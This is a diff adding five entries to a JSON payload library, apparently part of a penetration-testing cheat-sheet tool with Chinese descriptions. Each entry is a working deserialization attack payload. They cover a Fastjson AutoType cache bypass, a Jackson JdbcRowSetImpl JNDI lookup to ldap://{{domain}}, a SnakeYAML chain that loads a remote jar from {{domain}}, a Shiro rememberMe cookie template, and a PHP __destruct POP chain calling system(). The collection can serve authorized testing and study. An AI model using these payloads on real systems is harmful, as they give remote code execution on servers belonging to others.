@@ -146,6 +146,87 @@
       "vars": [],
       "risk": "low",
       "source": "通用手法"
+    },
+    {
+      "id": "deser-fastjson-cache",
+      "title": "Fastjson 1.2.47 缓存绕过",
+      "category": "Java 系",
+      "code": "{\"@type\":\"java.lang.Class\",\"val\":\"com.sun.rowset.JdbcRowSetImpl\"}",
+      "desc": "先用 java.lang.Class 把目标类写入 AutoType 缓存，再发送 JdbcRowSetImpl 触发 JNDI；适用于 1.2.47 等旧版本。",
+      "tags": [
+        "deser",
+        "fastjson",
+        "java"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "deser-jackson-jdbc",
+      "title": "Jackson 多态 JdbcRowSetImpl",
+      "category": "Java 系",
+      "code": "[\"com.sun.rowset.JdbcRowSetImpl\",{\"dataSourceName\":\"ldap://{{domain}}/x\",\"autoCommit\":true}]",
+      "desc": "开启 default typing 的 Jackson 反序列化链，属性赋值时触发 JNDI 查询。",
+      "tags": [
+        "deser",
+        "jackson",
+        "java"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "deser-snakeyaml",
+      "title": "SnakeYAML 远程 Jar 加载",
+      "category": "Java 系",
+      "code": "!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL [\"http://{{domain}}/yaml.jar\"]]]]",
+      "desc": "使用不安全构造器解析 YAML 时可实例化任意类并加载远程 Jar；需目标可出网。",
+      "tags": [
+        "deser",
+        "snakeyaml",
+        "java"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "deser-shiro-rememberme",
+      "title": "Shiro rememberMe 反序列化",
+      "category": "Java 系",
+      "code": "Cookie: rememberMe={{payload_base64}}",
+      "desc": "用 ysoserial 生成链后 Base64 放入 Cookie；若目标仍使用默认或弱 AES 密钥即可触发。",
+      "tags": [
+        "deser",
+        "shiro",
+        "java"
+      ],
+      "vars": [
+        "payload_base64"
+      ],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "deser-php-destruct",
+      "title": "PHP __destruct 触发点",
+      "category": "PHP 系",
+      "code": "<?php\nclass Demo {\n  public $cmd = 'id';\n  public function __destruct() { system($this->cmd); }\n}\necho serialize(new Demo());",
+      "desc": "构造最小 POP 链理解触发方式；实战需替换为目标应用中真实存在且属性可控的类。",
+      "tags": [
+        "deser",
+        "php",
+        "pop"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
